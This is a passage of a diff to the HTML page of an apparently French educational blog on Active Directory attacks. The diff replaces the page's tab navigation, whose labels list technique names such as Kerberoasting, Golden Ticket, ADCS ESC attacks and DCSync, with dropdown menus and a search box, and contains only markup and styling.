@@ -14,7 +14,7 @@
 
 <meta name="author" content="RedFish">
 <meta name="description" content="Des séquences animées pour comprendre la mécanique des attaques Active Directory : qui parle au contrôleur de domaine, ce qu&rsquo;il obtient en retour, et où la faille se trouve exactement. Chaque diagramme se lit comme une conversation entre l&rsquo;attaquant, le DC et la cible — avance étape par étape avec les boutons, ou lance la lecture.
-Choisis une famille, puis une attaque. Le lien dans la barre d&rsquo;adresse (#golden-ticket par exemple) ouvre directement une fiche.">
+Choisis une famille, une sous-famille et une attaque dans les menus en haut, ou cherche une attaque avec la recherche. Le lien dans la barre d&rsquo;adresse (#golden-ticket par exemple) ouvre directement une fiche.">
 <meta name="keywords" content="blog,cybersecurity,ctf,personal">
 
 
@@ -22,13 +22,13 @@ Choisis une famille, puis une attaque. Le lien dans la barre d&rsquo;adresse (#g
 	<meta name="twitter:card" content="summary">
 	<meta name="twitter:title" content="Attaques Active Directory">
 	<meta name="twitter:description" content="Des séquences animées pour comprendre la mécanique des attaques Active Directory : qui parle au contrôleur de domaine, ce qu’il obtient en retour, et où la faille se trouve exactement. Chaque diagramme se lit comme une conversation entre l’attaquant, le DC et la cible — avance étape par étape avec les boutons, ou lance la lecture.
-Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golden-ticket par exemple) ouvre directement une fiche.">
+Choisis une famille, une sous-famille et une attaque dans les menus en haut, ou cherche une attaque avec la recherche. Le lien dans la barre d’adresse (#golden-ticket par exemple) ouvre directement une fiche.">
 
 <meta property="og:url" content="https://www.axolol.fr/attaques-ad/">
 	<meta property="og:site_name" content="RedFish">
 	<meta property="og:title" content="Attaques Active Directory">
 	<meta property="og:description" content="Des séquences animées pour comprendre la mécanique des attaques Active Directory : qui parle au contrôleur de domaine, ce qu’il obtient en retour, et où la faille se trouve exactement. Chaque diagramme se lit comme une conversation entre l’attaquant, le DC et la cible — avance étape par étape avec les boutons, ou lance la lecture.
-Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golden-ticket par exemple) ouvre directement une fiche.">
+Choisis une famille, une sous-famille et une attaque dans les menus en haut, ou cherche une attaque avec la recherche. Le lien dans la barre d’adresse (#golden-ticket par exemple) ouvre directement une fiche.">
 	<meta property="og:locale" content="fr">
 	<meta property="og:type" content="article">
 		<meta property="article:published_time" content="2026-12-10T00:00:00+00:00">
@@ -163,24 +163,30 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
     </header>
 
     <p>Des séquences animées pour comprendre la mécanique des attaques Active Directory : qui parle au contrôleur de domaine, ce qu&rsquo;il obtient en retour, et où la faille se trouve exactement. Chaque diagramme se lit comme une conversation entre l&rsquo;attaquant, le DC et la cible — avance étape par étape avec les boutons, ou lance la lecture.</p>
-<p>Choisis une famille, puis une attaque. Le lien dans la barre d&rsquo;adresse (<code>#golden-ticket</code> par exemple) ouvre directement une fiche.</p>
+<p>Choisis une famille, une sous-famille et une attaque dans les menus en haut, ou cherche une attaque avec la recherche. Le lien dans la barre d&rsquo;adresse (<code>#golden-ticket</code> par exemple) ouvre directement une fiche.</p>
 <style>
   .ad-tabs { --ad-fond: #fff; --ad-fond-2: #f1f3f5; --ad-texte: #212121; --ad-sourd: #5a626b; --ad-bord: #c5ccd3; --ad-accent: #0b6fbd; --ad-accent-fond: rgba(11,111,189,.10); margin: 1.75rem 0 2.5rem; }
   body.colorscheme-dark .ad-tabs { --ad-fond: #212121; --ad-fond-2: #2b2b2b; --ad-texte: #dadada; --ad-sourd: #8b949e; --ad-bord: #454b52; --ad-accent: #42a5f5; --ad-accent-fond: rgba(66,165,245,.13); }
   @media (prefers-color-scheme: dark) { body.colorscheme-auto .ad-tabs { --ad-fond: #212121; --ad-fond-2: #2b2b2b; --ad-texte: #dadada; --ad-sourd: #8b949e; --ad-bord: #454b52; --ad-accent: #42a5f5; --ad-accent-fond: rgba(66,165,245,.13); } }
 
-  .ad-barre { display: none; gap: 6px; margin: 0; padding: 2px 2px 10px; overflow-x: auto; -webkit-overflow-scrolling: touch; overscroll-behavior-x: contain; scrollbar-width: thin; }
-  .ad-js .ad-barre { display: flex; }
-  .ad-barre[hidden] { display: none !important; }
-  .ad-barre--familles { flex-wrap: wrap; border-bottom: 1px solid var(--ad-bord); margin-bottom: 10px; }
-  .ad-barre--sous, .ad-barre--feuilles { flex-wrap: nowrap; }
-  .ad-onglet { flex: 0 0 auto; min-height: 44px; padding: 8px 14px; border: 1px solid var(--ad-bord); border-radius: 4px; background: var(--ad-fond); color: var(--ad-texte); font: 600 14px/1.2 -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; cursor: pointer; white-space: nowrap; touch-action: manipulation; }
-  .ad-onglet:hover { border-color: var(--ad-accent); color: var(--ad-accent); }
-  .ad-onglet:focus-visible { outline: 3px solid var(--ad-accent); outline-offset: 2px; }
-  .ad-onglet[aria-selected="true"] { border-color: var(--ad-accent); background: var(--ad-accent-fond); color: var(--ad-accent); }
-  .ad-onglet--sous { font-weight: 500; background: transparent; }
-  .ad-onglet--feuille { font-weight: 400; font-size: 13px; background: transparent; }
-  .ad-onglet--feuille[aria-selected="true"] { font-weight: 600; }
+  .ad-controles { display: grid; grid-template-columns: minmax(0, 1fr) minmax(0, 1fr) minmax(0, 1fr); gap: 10px; margin: 1.25rem 0 1.5rem; padding-bottom: 1rem; border-bottom: 1px solid var(--ad-bord); }
+  .ad-choix { display: flex; flex-direction: column; gap: 4px; min-width: 0; color: var(--ad-sourd); font: 500 11px/1 -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; letter-spacing: .08em; text-transform: uppercase; }
+  .ad-choix[hidden] { display: none; }
+  .ad-choix select { min-height: 44px; min-width: 0; padding: 8px 10px; border: 1px solid var(--ad-bord); border-radius: 6px; background: var(--ad-fond); color: var(--ad-texte); font: 500 14px/1.3 -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; cursor: pointer; text-overflow: ellipsis; }
+  .ad-choix select:focus-visible { outline: 3px solid var(--ad-accent); outline-offset: 2px; }
+  .ad-choix select:disabled { opacity: .5; cursor: default; }
+
+  .ad-recherche { grid-column: 1 / -1; position: relative; }
+  .ad-recherche input { width: 100%; min-height: 44px; padding: 8px 12px; border: 1px solid var(--ad-bord); border-radius: 6px; background: var(--ad-fond); color: var(--ad-texte); font: 400 15px/1.3 -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+  .ad-recherche input::placeholder { color: var(--ad-sourd); }
+  .ad-recherche input:focus-visible { outline: 3px solid var(--ad-accent); outline-offset: 2px; }
+  .ad-resultats { position: absolute; z-index: 30; top: calc(100% + 6px); left: 0; right: 0; margin: 0; padding: 4px; list-style: none; background: var(--ad-fond); border: 1px solid var(--ad-bord); border-radius: 6px; max-height: 340px; overflow-y: auto; }
+  .ad-resultats[hidden] { display: none; }
+  .ad-resultats li { padding: 9px 11px; border-radius: 4px; cursor: pointer; }
+  .ad-resultats li:hover, .ad-resultats li.ad-survol { background: var(--ad-accent-fond); }
+  .ad-resultats .ad-nom { display: block; color: var(--ad-texte); font: 600 14px/1.35 -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+  .ad-resultats .ad-fil { display: block; color: var(--ad-sourd); font: 400 12px/1.4 -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+  .ad-resultats .ad-vide { color: var(--ad-sourd); cursor: default; font: 400 14px/1.4 -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
 
   .ad-js [data-panneau] { display: none; }
   .ad-js [data-panneau].est-actif { display: block; }
@@ -194,227 +200,52 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
   .ad-schema__cadre { display: block; width: 100%; height: 620px; border: 1px solid var(--ad-bord); border-radius: 6px; background: #212121; }
   .ad-schema__secours { margin: 0; padding: 12px 16px; border: 1px dashed var(--ad-bord); border-radius: 6px; }
 
-  @media (max-width: 768px) { .ad-barre--familles { flex-wrap: nowrap; } }
+  @media (max-width: 768px) {
+    .ad-controles { grid-template-columns: minmax(0, 1fr) minmax(0, 1fr); }
+    .ad-choix--attaque { grid-column: 1 / -1; }
+  }
 
   @media print {
-    .ad-barre { display: none !important; }
+    .ad-controles { display: none !important; }
     .ad-js [data-panneau] { display: none; }
     .ad-js [data-panneau].est-actif { display: block; }
   }
 </style>
 
 <section class="ad-tabs" data-ad-tabs>
-  <div class="ad-barre ad-barre--familles" role="tablist" aria-label="Familles d'attaques">
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="kerberos">Kerberos</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="delegations">Délégations</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="adcs">Certificats (ADCS)</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="relay">Relais NTLM &amp; coercition</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="reseau">Empoisonnement réseau</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="credentials">Credentials</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="acl">ACL &amp; GPO</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="confiances">Confiances</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="exchange">Exchange</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="ecosysteme">Écosystème</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="lateral">Mouvement latéral</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="local">Escalade locale Windows</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="persistence">Persistance domaine</button>
-    <button type="button" class="ad-onglet ad-onglet--famille" role="tab" aria-selected="false" tabindex="-1" data-chemin="hybride">Hybride Entra ID &amp; ADFS</button>
-  </div>
-  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Kerberos" data-parent="kerberos">
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="kerberos/fondamentaux">Fondamentaux</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="kerberos/roasting">Roasting</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="kerberos/forges">Forges de tickets</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="kerberos/conversion">Hash vers ticket</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Fondamentaux" data-parent="kerberos/fondamentaux">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-kerberos-cles" aria-controls="ad-p-kerberos-cles" aria-selected="false" tabindex="-1" data-chemin="kerberos/fondamentaux/kerberos-cles" data-panneau="kerberos-cles">Kerberos : qui chiffre quoi</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Roasting" data-parent="kerberos/roasting">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-kerberoasting" aria-controls="ad-p-kerberoasting" aria-selected="false" tabindex="-1" data-chemin="kerberos/roasting/kerberoasting" data-panneau="kerberoasting">Kerberoasting</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-as-rep-roasting" aria-controls="ad-p-as-rep-roasting" aria-selected="false" tabindex="-1" data-chemin="kerberos/roasting/as-rep-roasting" data-panneau="as-rep-roasting">AS-REP Roasting</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Forges de tickets" data-parent="kerberos/forges">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-golden-ticket" aria-controls="ad-p-golden-ticket" aria-selected="false" tabindex="-1" data-chemin="kerberos/forges/golden-ticket" data-panneau="golden-ticket">Golden Ticket</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-silver-ticket" aria-controls="ad-p-silver-ticket" aria-selected="false" tabindex="-1" data-chemin="kerberos/forges/silver-ticket" data-panneau="silver-ticket">Silver Ticket</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-diamond-ticket" aria-controls="ad-p-diamond-ticket" aria-selected="false" tabindex="-1" data-chemin="kerberos/forges/diamond-ticket" data-panneau="diamond-ticket">Diamond Ticket</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Hash vers ticket" data-parent="kerberos/conversion">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-overpass-the-hash" aria-controls="ad-p-overpass-the-hash" aria-selected="false" tabindex="-1" data-chemin="kerberos/conversion/overpass-the-hash" data-panneau="overpass-the-hash">Overpass-the-Hash (Pass-the-Key)</button>
-  </div>
-  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Délégations" data-parent="delegations">
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="delegations/s4u">Délégation contrainte (S4U)</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="delegations/non-contrainte">Délégation non contrainte</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Délégation contrainte (S4U)" data-parent="delegations/s4u">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-rbcd" aria-controls="ad-p-rbcd" aria-selected="false" tabindex="-1" data-chemin="delegations/s4u/rbcd" data-panneau="rbcd">RBCD</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-delegation-contrainte" aria-controls="ad-p-delegation-contrainte" aria-selected="false" tabindex="-1" data-chemin="delegations/s4u/delegation-contrainte" data-panneau="delegation-contrainte">Délégation contrainte classique</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-s4u2self" aria-controls="ad-p-s4u2self" aria-selected="false" tabindex="-1" data-chemin="delegations/s4u/s4u2self" data-panneau="s4u2self">S4U2Self</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Délégation non contrainte" data-parent="delegations/non-contrainte">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-delegation-non-contrainte" aria-controls="ad-p-delegation-non-contrainte" aria-selected="false" tabindex="-1" data-chemin="delegations/non-contrainte/delegation-non-contrainte" data-panneau="delegation-non-contrainte">Délégation non contrainte</button>
-  </div>
-  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Certificats (ADCS)" data-parent="adcs">
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="adcs/modeles">Modèles de certificat</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="adcs/relais">Relais vers la CA</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="adcs/mapping">Correspondance de certificats</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="adcs/objets">Comptes et objets</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Modèles de certificat" data-parent="adcs/modeles">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc1" aria-controls="ad-p-esc1" aria-selected="false" tabindex="-1" data-chemin="adcs/modeles/esc1" data-panneau="esc1">ESC1</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc2-esc3" aria-controls="ad-p-esc2-esc3" aria-selected="false" tabindex="-1" data-chemin="adcs/modeles/esc2-esc3" data-panneau="esc2-esc3">ESC2 &amp; ESC3</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc4" aria-controls="ad-p-esc4" aria-selected="false" tabindex="-1" data-chemin="adcs/modeles/esc4" data-panneau="esc4">ESC4</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc6" aria-controls="ad-p-esc6" aria-selected="false" tabindex="-1" data-chemin="adcs/modeles/esc6" data-panneau="esc6">ESC6</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc15" aria-controls="ad-p-esc15" aria-selected="false" tabindex="-1" data-chemin="adcs/modeles/esc15" data-panneau="esc15">ESC15</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Relais vers la CA" data-parent="adcs/relais">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc8" aria-controls="ad-p-esc8" aria-selected="false" tabindex="-1" data-chemin="adcs/relais/esc8" data-panneau="esc8">ESC8</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc11" aria-controls="ad-p-esc11" aria-selected="false" tabindex="-1" data-chemin="adcs/relais/esc11" data-panneau="esc11">ESC11</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Correspondance de certificats" data-parent="adcs/mapping">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc9" aria-controls="ad-p-esc9" aria-selected="false" tabindex="-1" data-chemin="adcs/mapping/esc9" data-panneau="esc9">ESC9</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc10" aria-controls="ad-p-esc10" aria-selected="false" tabindex="-1" data-chemin="adcs/mapping/esc10" data-panneau="esc10">ESC10</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc16" aria-controls="ad-p-esc16" aria-selected="false" tabindex="-1" data-chemin="adcs/mapping/esc16" data-panneau="esc16">ESC16</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Comptes et objets" data-parent="adcs/objets">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-certifried" aria-controls="ad-p-certifried" aria-selected="false" tabindex="-1" data-chemin="adcs/objets/certifried" data-panneau="certifried">Certifried</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-shadow-credentials" aria-controls="ad-p-shadow-credentials" aria-selected="false" tabindex="-1" data-chemin="adcs/objets/shadow-credentials" data-panneau="shadow-credentials">Shadow Credentials</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-esc17" aria-controls="ad-p-esc17" aria-selected="false" tabindex="-1" data-chemin="adcs/objets/esc17" data-panneau="esc17">ESC17</button>
-  </div>
-  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Relais NTLM &amp; coercition" data-parent="relay">
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="relay/coercition">Coercition</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="relay/relais">Relais</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Coercition" data-parent="relay/coercition">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-petitpotam" aria-controls="ad-p-petitpotam" aria-selected="false" tabindex="-1" data-chemin="relay/coercition/petitpotam" data-panneau="petitpotam">PetitPotam</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-printerbug" aria-controls="ad-p-printerbug" aria-selected="false" tabindex="-1" data-chemin="relay/coercition/printerbug" data-panneau="printerbug">PrinterBug</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-dfscoerce-shadowcoerce" aria-controls="ad-p-dfscoerce-shadowcoerce" aria-selected="false" tabindex="-1" data-chemin="relay/coercition/dfscoerce-shadowcoerce" data-panneau="dfscoerce-shadowcoerce">DFSCoerce &amp; ShadowCoerce</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-privexchange" aria-controls="ad-p-privexchange" aria-selected="false" tabindex="-1" data-chemin="relay/coercition/privexchange" data-panneau="privexchange">PrivExchange</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Relais" data-parent="relay/relais">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-relais-ldap-rbcd" aria-controls="ad-p-relais-ldap-rbcd" aria-selected="false" tabindex="-1" data-chemin="relay/relais/relais-ldap-rbcd" data-panneau="relais-ldap-rbcd">Relais NTLM vers LDAP</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-webdav-webclient" aria-controls="ad-p-webdav-webclient" aria-selected="false" tabindex="-1" data-chemin="relay/relais/webdav-webclient" data-panneau="webdav-webclient">WebDAV &amp; WebClient</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-cve-2025-33073" aria-controls="ad-p-cve-2025-33073" aria-selected="false" tabindex="-1" data-chemin="relay/relais/cve-2025-33073" data-panneau="cve-2025-33073">CVE-2025-33073</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-drop-the-mic" aria-controls="ad-p-drop-the-mic" aria-selected="false" tabindex="-1" data-chemin="relay/relais/drop-the-mic" data-panneau="drop-the-mic">Drop the MIC</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-relais-exchange" aria-controls="ad-p-relais-exchange" aria-selected="false" tabindex="-1" data-chemin="relay/relais/relais-exchange" data-panneau="relais-exchange">Relais NTLM vers Exchange</button>
-  </div>
-  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Empoisonnement réseau" data-parent="reseau">
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="reseau/noms">Résolution de noms</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="reseau/dns">DHCP, DNS &amp; proxy</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Résolution de noms" data-parent="reseau/noms">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-empoisonnement-llmnr" aria-controls="ad-p-empoisonnement-llmnr" aria-selected="false" tabindex="-1" data-chemin="reseau/noms/empoisonnement-llmnr" data-panneau="empoisonnement-llmnr">LLMNR, NBT-NS &amp; mDNS</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-mitm6" aria-controls="ad-p-mitm6" aria-selected="false" tabindex="-1" data-chemin="reseau/noms/mitm6" data-panneau="mitm6">mitm6</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : DHCP, DNS &amp; proxy" data-parent="reseau/dns">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-adidns" aria-controls="ad-p-adidns" aria-selected="false" tabindex="-1" data-chemin="reseau/dns/adidns" data-panneau="adidns">ADIDNS</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-wpad" aria-controls="ad-p-wpad" aria-selected="false" tabindex="-1" data-chemin="reseau/dns/wpad" data-panneau="wpad">WPAD</button>
-  </div>
-  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Credentials" data-parent="credentials">
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="credentials/replication">Réplication et base</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="credentials/secrets">Secrets du domaine</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="credentials/poste">Poste de travail</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Réplication et base" data-parent="credentials/replication">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-dcsync" aria-controls="ad-p-dcsync" aria-selected="false" tabindex="-1" data-chemin="credentials/replication/dcsync" data-panneau="dcsync">DCSync</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-ntdsdit" aria-controls="ad-p-ntdsdit" aria-selected="false" tabindex="-1" data-chemin="credentials/replication/ntdsdit" data-panneau="ntdsdit">Extraction de ntds.dit</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Secrets du domaine" data-parent="credentials/secrets">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-gpp-cpassword" aria-controls="ad-p-gpp-cpassword" aria-selected="false" tabindex="-1" data-chemin="credentials/secrets/gpp-cpassword" data-panneau="gpp-cpassword">GPP cpassword</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-laps" aria-controls="ad-p-laps" aria-selected="false" tabindex="-1" data-chemin="credentials/secrets/laps" data-panneau="laps">LAPS</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-gmsa" aria-controls="ad-p-gmsa" aria-selected="false" tabindex="-1" data-chemin="credentials/secrets/gmsa" data-panneau="gmsa">gMSA</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Poste de travail" data-parent="credentials/poste">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-lsass" aria-controls="ad-p-lsass" aria-selected="false" tabindex="-1" data-chemin="credentials/poste/lsass" data-panneau="lsass">Dump de LSASS</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-token-impersonation" aria-controls="ad-p-token-impersonation" aria-selected="false" tabindex="-1" data-chemin="credentials/poste/token-impersonation" data-panneau="token-impersonation">Impersonation de token</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-ticket-export" aria-controls="ad-p-ticket-export" aria-selected="false" tabindex="-1" data-chemin="credentials/poste/ticket-export" data-panneau="ticket-export">Export de tickets Kerberos</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-password-spraying" aria-controls="ad-p-password-spraying" aria-selected="false" tabindex="-1" data-chemin="credentials/poste/password-spraying" data-panneau="password-spraying">Password spraying</button>
-  </div>
-  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de ACL &amp; GPO" data-parent="acl">
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="acl/droits">Droits sur les objets</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="acl/groupes">Groupes et délégations d&#39;OU</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="acl/gpo">GPO</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Droits sur les objets" data-parent="acl/droits">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-genericall-groupe" aria-controls="ad-p-genericall-groupe" aria-selected="false" tabindex="-1" data-chemin="acl/droits/genericall-groupe" data-panneau="genericall-groupe">GenericAll sur un groupe</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-droits-ordinateur" aria-controls="ad-p-droits-ordinateur" aria-selected="false" tabindex="-1" data-chemin="acl/droits/droits-ordinateur" data-panneau="droits-ordinateur">Droits d&#39;écriture sur un ordinateur</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-writeowner-writedacl" aria-controls="ad-p-writeowner-writedacl" aria-selected="false" tabindex="-1" data-chemin="acl/droits/writeowner-writedacl" data-panneau="writeowner-writedacl">WriteOwner puis WriteDACL</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-genericall-utilisateur" aria-controls="ad-p-genericall-utilisateur" aria-selected="false" tabindex="-1" data-chemin="acl/droits/genericall-utilisateur" data-panneau="genericall-utilisateur">GenericAll sur un utilisateur</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Groupes et délégations d&#39;OU" data-parent="acl/groupes">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-exchange-windows-permissions" aria-controls="ad-p-exchange-windows-permissions" aria-selected="false" tabindex="-1" data-chemin="acl/groupes/exchange-windows-permissions" data-panneau="exchange-windows-permissions">Exchange Windows Permissions</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-badsuccessor" aria-controls="ad-p-badsuccessor" aria-selected="false" tabindex="-1" data-chemin="acl/groupes/badsuccessor" data-panneau="badsuccessor">BadSuccessor</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : GPO" data-parent="acl/gpo">
